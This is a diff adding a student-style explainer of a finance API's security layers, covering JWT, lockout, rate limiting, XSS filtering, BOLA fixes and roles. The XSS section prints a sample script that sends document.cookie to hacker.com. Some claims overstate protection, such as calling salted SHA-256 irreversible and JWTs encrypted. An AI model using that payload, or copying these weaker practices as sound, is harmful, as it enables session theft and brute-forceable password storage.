@@ -1,0 +1,429 @@
+================================================================
+GSIPS — Security Explained in Simple Terms
+What we implemented and why — for presentation and understanding
+================================================================
+
+
+PART 1 — WHAT IS SECURITY IN A WEB API?
+================================================================
+
+When you build a backend API, anyone on the internet can send
+requests to your endpoints. Without security:
+
+  - Anyone can register as admin
+  - Anyone can see other users' data
+  - Anyone can delete any account
+  - Attackers can guess passwords by trying millions of times
+  - Stolen passwords are stored as readable text in the database
+
+Security is a set of rules and checks that prevent all of this.
+GSIPS implements 10 security layers. Each one stops a different
+type of attack.
+
+
+================================================================
+PART 2 — THE 10 SECURITY LAYERS (simple explanations)
+================================================================
+
+
+LAYER 1 — JWT Authentication (Token-based login)
+----------------------------------------------------------------
+What it is:
+  When you login, the server gives you a "token" — a long
+  encrypted string. Every API call must include this token.
+  Without it, the server rejects the request.
+
+Real-world analogy:
+  Like a concert wristband. You pay at the entrance (login),
+  get a wristband (token), and show it at every gate (every API).
+  No wristband = no entry.
+
+What we use:
+  JWT = JSON Web Token. The token contains your accountId,
+  email and role. It is signed with a secret key — so nobody
+  can fake or modify it.
+
+How to see it working:
+  Try any API in Swagger without clicking Authorize.
+  You get 403 Forbidden.
+  After you Authorize with your token, the same API returns data.
+
+Technical config:
+  Token lasts 15 minutes (900000 ms in application.properties)
+  Set in: JwtUtil.java → generateToken()
+  Checked on every request by: JwtFilter.java
+
+
+LAYER 2 — Refresh Token (Stay logged in securely)
+----------------------------------------------------------------
+What it is:
+  The access token lasts only 15 minutes (short = safer).
+  But you don't want users to login every 15 minutes.
+  So we give a second token — the "refresh token" — that lasts
+  7 days. When the access token expires, the client quietly
+  gets a new one using the refresh token.
+
+Where it is stored:
+  The refresh token is stored in an HttpOnly cookie.
+  HttpOnly means JavaScript CANNOT read it.
+  Even if an attacker injects malicious JavaScript on the page,
+  they cannot steal the refresh token.
+
+How to see it working:
+  POST /api/auth/login → response has accessToken in body
+  → and a Set-Cookie header with refreshToken
+  POST /api/auth/refresh → sends the cookie → gets new accessToken
+
+Technical config:
+  Refresh token: 7 days (604800000 ms)
+  Set in: AuthController.java → setRefreshCookie()
+
+
+LAYER 3 — Password Hashing (Stored safely in DB)
+----------------------------------------------------------------
+What it is:
+  Passwords are NEVER stored as plain text in the database.
+  We use SHA-256 algorithm + random "salt" to convert the
+  password into an unreadable string before saving.
+
+What is salt?
+  A random 16-byte value added to the password before hashing.
+  This means even if two users have the same password,
+  their stored hashes look completely different.
+
+Example:
+  Password: Test@1234
+  Stored in DB: dGhpcyBpcyBhIHNhbHQ=$5e884898da28047151...
+  (impossible to reverse back to Test@1234)
+
+Why this matters:
+  If the database is hacked, the attacker only gets the hashes.
+  They cannot reverse the hash back to the original password.
+
+How to verify:
+  Register → open pgAdmin → check accounts table
+  → password_hash column will show hashed value, never Test@1234
+
+Technical location:
+  AccountServiceImpl.java → hashPassword() and verifyPassword()
+
+
+LAYER 4 — Account Lockout (Stops brute force attacks)
+----------------------------------------------------------------
+What is a brute force attack?
+  An attacker writes a program that tries millions of password
+  combinations automatically until it finds the right one.
+
+What we do:
+  After 5 consecutive wrong passwords on the same account,
+  the account is locked for 30 minutes.
+  Correct password during lock = still shows "Account locked".
+
+What is stored:
+  failed_login_attempts column in accounts table.
+  locked_until column with the unlock timestamp.
+
+The lock survives server restart:
+  Because it is stored in the database, not just in memory.
+
+How to verify:
+  Enter wrong password 5 times → 6th attempt (even correct)
+  → "Account is temporarily locked. Try again in 30 minute(s)."
+  Check DB: SELECT locked_until FROM accounts WHERE email='...'
+
+Technical location:
+  AccountLockoutService.java → handleFailedAttempt()
+  Uses REQUIRES_NEW transaction so the lock saves even when
+  login throws an exception.
+
+
+LAYER 5 — Rate Limiting (Stops automated attacks)
+----------------------------------------------------------------
+What it is:
+  Even if an attacker knows the lockout rule, they could try
+  5 wrong passwords → wait 30 min → try 5 more → repeat forever.
+  Rate limiting adds another layer: maximum 5 requests per
+  minute per IP address on all auth endpoints.
+
+What happens:
+  6th request within 1 minute from same IP
+  → 429 Too Many Requests
+  → "Too many attempts. Please wait 1 minute."
+
+Technical location:
+  RateLimitFilter.java → in-memory ConcurrentHashMap
+  Tracks [IP address → [attempt count, window start time]]
+
+
+LAYER 6 — Token Blacklisting (Logout actually works)
+----------------------------------------------------------------
+The problem without this:
+  JWT tokens are stateless — the server does not store them.
+  So if a user logs out but someone captured their token,
+  that token is still valid until it expires (15 min).
+
+What we do:
+  When you logout, we add your access token to a blacklist.
+  JwtFilter checks the blacklist on every request.
+  Blacklisted token → 403 Forbidden — even if not expired.
+
+How to verify:
+  Login → copy token → Logout → use the same token in Swagger
+  → 403 Forbidden (it is blacklisted)
+
+Technical location:
+  TokenBlacklistService.java → Set<String> blacklist
+  AuthController.java → logout() → blacklist.blacklist(token)
+
+
+LAYER 7 — Input Sanitization (Stops XSS attacks)
+----------------------------------------------------------------
+What is XSS (Cross-Site Scripting)?
+  An attacker puts malicious JavaScript in input fields.
+  Example: In the "Name" field they enter:
+  <script>document.location='hacker.com?c='+document.cookie</script>
+
+  When another user views this name, the script runs in their
+  browser and steals their session cookie.
+
+What we do:
+  Before any request reaches a controller, we strip all HTML
+  tags and JavaScript from the input parameters.
+
+  <script>alert('xss')</script>  → (empty string)
+  <img onerror="steal()">        → (empty string)
+  javascript:void(0)             → (empty string)
+
+Technical location:
+  SanitizationFilter.java → wraps every request
+
+
+LAYER 8 — HTTP Security Headers (Browser-level protection)
+----------------------------------------------------------------
+What it is:
+  The server adds special headers to every response that tells
+  the browser how to protect the page.
+
+Headers we add:
+
+  X-Frame-Options: DENY
+  → Prevents our site from being embedded in an iframe.
+  → Stops "clickjacking" attacks where users are tricked into
+    clicking invisible buttons on a fake overlay.
+
+  X-Content-Type-Options: nosniff
+  → Prevents the browser from guessing the file type.
+  → Stops MIME confusion attacks.
+
+  Content-Security-Policy
+  → Tells the browser which sources are allowed to load scripts.
+  → default-src 'self' means only our own domain is trusted.
+
+  Referrer-Policy: strict-origin-when-cross-origin
+  → Controls what URL is sent in the Referrer header.
+  → Prevents URL leakage to third party sites.
+
+How to see it:
+  Call any API in Swagger → check Response Headers section
+  → x-frame-options: DENY is visible there.
+
+Technical location:
+  SecurityConfig.java → .headers(h -> h.frameOptions()...)
+
+
+LAYER 9 — Password Reset (Secure forgot password flow)
+----------------------------------------------------------------
+What it is:
+  A secure way for users to reset their password without
+  needing to know the current one.
+
+How it works step by step:
+  1. User calls POST /api/auth/forgot-password with email
+  2. Server generates a UUID token (32 random hex chars)
+  3. Token is saved in DB with 15-minute expiry timestamp
+  4. Token is returned in response (in production: sent by email)
+  5. User calls POST /api/auth/reset-password with token + new password
+  6. Server checks token is valid, not expired, not used before
+  7. Password updated, token deleted from DB (single-use)
+  8. Account lockout cleared (if locked)
+
+Security properties:
+  - Token is cryptographically random UUID (122 bits of entropy)
+  - 15-minute expiry window
+  - Token deleted after use — cannot be reused
+  - Email enumeration prevented — same response for known/unknown email
+
+Technical location:
+  AccountServiceImpl.java → forgotPassword() and resetPassword()
+  Account entity → reset_token, reset_token_expiry columns
+
+
+LAYER 10 — Password Strength (Weak passwords rejected)
+----------------------------------------------------------------
+What it is:
+  Enforces a minimum password quality before allowing registration
+  or password reset.
+
+Requirements:
+  - At least 8 characters
+  - At least 1 UPPERCASE letter
+  - At least 1 lowercase letter
+  - At least 1 digit (0-9)
+  - At least 1 special character: @ $ ! % * ? & _ # ^
+
+Examples:
+  "password"   → REJECTED (no uppercase, no digit, no special)
+  "Password"   → REJECTED (no digit, no special)
+  "Password1"  → REJECTED (no special character)
+  "Test@1234"  → ACCEPTED ✅
+
+Technical location:
+  AccountServiceImpl.java → PASSWORD_STRENGTH regex pattern
+  Validated in: validatePasswordStrength()
+  Also enforced via @Pattern on RegisterRequestDTO and ResetPasswordDTO
+
+
+================================================================
+PART 3 — WHAT IS BOLA?
+(Broken Object Level Authorization — OWASP #1 API Vulnerability)
+================================================================
+
+BOLA stands for Broken Object Level Authorization.
+It is the number 1 most common security vulnerability in APIs
+according to OWASP (Open Web Application Security Project).
+
+SIMPLE EXPLANATION:
+  Imagine investor Arjun has SIP with ID = "abc-123".
+  Another investor Priya somehow finds out the ID "abc-123".
+  If the API does not check WHO is asking for "abc-123",
+  Priya can call GET /api/sips/abc-123 and see Arjun's SIP.
+  This is BOLA — accessing someone else's object (SIP, ticket,
+  notification etc.) just by knowing the ID.
+
+THE ATTACK:
+  Attacker registers an account.
+  They look at the response to their own API calls and see UUIDs.
+  They change the UUID in the request to someone else's UUID.
+  If there's no check → they see that person's data.
+
+HOW WE FIXED IT IN GSIPS:
+
+  Fix 1 — Remove accountId from all inputs:
+    OLD (vulnerable):
+      POST /api/sips
+      Body: { "accountId": "victim-uuid", "monthlyAmount": 5000 }
+      → Attacker passes victim's accountId and creates SIP as them
+
+    NEW (secure):
+      POST /api/sips
+      Body: { "monthlyAmount": 5000 }
+      → accountId extracted from JWT automatically
+      → Cannot be passed or changed by the client
+
+  Fix 2 — Remove accountId from URLs:
+    OLD (vulnerable):
+      GET /api/sips/account/victim-uuid
+      → Anyone with a token can see any investor's SIPs
+
+    NEW (secure):
+      GET /api/sips/mine
+      → No UUID in URL
+      → Returns only the logged-in investor's SIPs
+
+  Fix 3 — Ownership check on every action:
+    OLD (vulnerable):
+      PUT /api/sips/abc-123/pause
+      → Any investor with a valid token can pause Arjun's SIP
+
+    NEW (secure):
+      PUT /api/sips/abc-123/pause
+      → Controller checks: does sip.accountId == JWT accountId?
+      → If not → 400 "This SIP does not belong to your account"
+
+  Fix 4 — Portfolio isolation:
+    OLD (vulnerable):
+      GET /api/portfolio/summary/victim-uuid
+      → Admin and investor both see portfolio by ID
+
+    NEW (secure):
+      Investor: GET /api/portfolio/summary (no ID needed)
+      → JWT extracts accountId automatically
+      Admin: GET /api/portfolio/summary?accountId=investor-uuid
+      → Admin must explicitly pass ID to view someone's portfolio
+      → Admin calling without ID gets: "Admin has no portfolio —
+        please provide ?accountId= to view an investor's portfolio"
+
+WHERE BOLA CHECKS ARE APPLIED IN GSIPS:
+  - SIP pause/resume/cancel/complete/delete → ownership check
+  - SIP instalment recording and viewing → ownership check
+  - SIP goals — add/view/update/delete → SIP ownership check
+  - Notifications — delete and mark read → ownership check
+  - Ticket messages → ticket ownership check
+  - Ticket attachments → ticket ownership check
+  - Post delete → ownership or moderator/admin check
+  - Comment delete → ownership or moderator/admin check
+  - Post tag link/unlink → post ownership check
+  - Portfolio → role-based resolution (investor=JWT, admin=param)
+
+
+================================================================
+PART 4 — ROLE-BASED ACCESS CONTROL (Who can do what)
+================================================================
+
+We have 5 roles. Each role can only access specific APIs.
+Spring Security enforces this using hasRole() checks.
+The role comes from the JWT token — it cannot be changed.
+
+INVESTOR (default — all public registrations):
+  → Own SIPs, goals, portfolio
+  → Own posts, comments, tickets, notifications
+  → Public community feed (read only)
+  → Cannot see other investors' data
+  → Cannot access admin APIs
+
+MODERATOR (created by super_admin):
+  → Can flag/remove posts and comments
+  → Can view and resolve post reports
+  → Cannot access SIPs, portfolio, tickets, accounts
+
+SUPPORT_AGENT (created by super_admin):
+  → Can view and manage all tickets
+  → Can send messages and update ticket status
+  → Cannot access SIPs, portfolio, accounts
+
+ANALYST (created by super_admin):
+  → Read-only access to audit logs, reports, tickets
+  → Can view any investor's portfolio with ?accountId=
+  → Cannot modify anything
+
+SUPER_ADMIN (created by another super_admin):
+  → Full access to everything
+  → Can create other admin accounts via POST /api/admin/create-admin
+  → Can suspend/delete any account
+  → Can view any investor's portfolio with ?accountId=
+  → Can manage funds, roles, permissions
+
+
+================================================================
+PART 5 — HOW TO PRESENT THIS TO FACULTY
+================================================================
+
+One-line summary:
+  "We implemented 10 enterprise-grade security layers including
+  JWT authentication, account lockout, rate limiting, token
+  blacklisting, XSS prevention, secure password reset, and
+  fixed all OWASP BOLA vulnerabilities by removing user IDs
+  from all API inputs and extracting them from the JWT token."
+
+Key points to mention:
+  1. "No accountId is passed by the client anywhere — all
+     extracted from the JWT token server-side"
+  2. "BOLA vulnerabilities eliminated — users cannot access
+     other users' data by guessing UUIDs"
+  3. "10 security layers — similar to production-grade APIs"
+  4. "Role isolation — 5 roles with fine-grained access control"
+  5. "Password reset with 15-minute expiry single-use token"
+
+================================================================
+END OF DOCUMENT
+================================================================
